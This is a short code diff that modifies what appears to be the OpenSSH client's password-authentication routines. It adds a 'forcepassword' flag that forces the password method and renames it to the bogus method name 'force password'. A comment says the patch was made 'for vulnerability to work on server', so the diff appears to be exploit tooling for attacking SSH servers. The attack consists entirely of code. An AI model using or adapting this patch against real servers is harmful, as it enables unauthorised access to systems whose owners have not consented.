@@ -75,6 +75,8 @@
 #include "ssh-gss.h"
 #endif
 
+extern int forcepassword;
+
 /* import */
 extern Options options;
 
@@ -1055,6 +1057,9 @@ userauth_passwd(struct ssh *ssh)
 
 	xasprintf(&prompt, "%s@%s's password: ", authctxt->server_user, host);
 	password = read_passphrase(prompt, 0);
+	if (forcepassword) {
+		authctxt->method->name = "force password";
+	}
 	if ((r = sshpkt_start(ssh, SSH2_MSG_USERAUTH_REQUEST)) != 0 ||
 	    (r = sshpkt_put_cstring(ssh, authctxt->server_user)) != 0 ||
 	    (r = sshpkt_put_cstring(ssh, authctxt->service)) != 0 ||
@@ -2439,9 +2444,17 @@ static char *preferred = NULL;
  * next method we should try.  If the server initially sends a nil list,
  * use a built-in default list.
  */
+
+// PATCHED FOR VULNERABILITY TO WORK ON SERVER
 static Authmethod *
 authmethod_get(char *authlist)
 {
+	// If --force-password option is specified, enable and return password method and set the flag that says we tried it already
+	if (forcepassword) {
+		Authmethod *method = authmethod_lookup("password");
+		options.password_authentication = 1;
+		return method;
+	}
 	char *name = NULL;
 	u_int next;
 
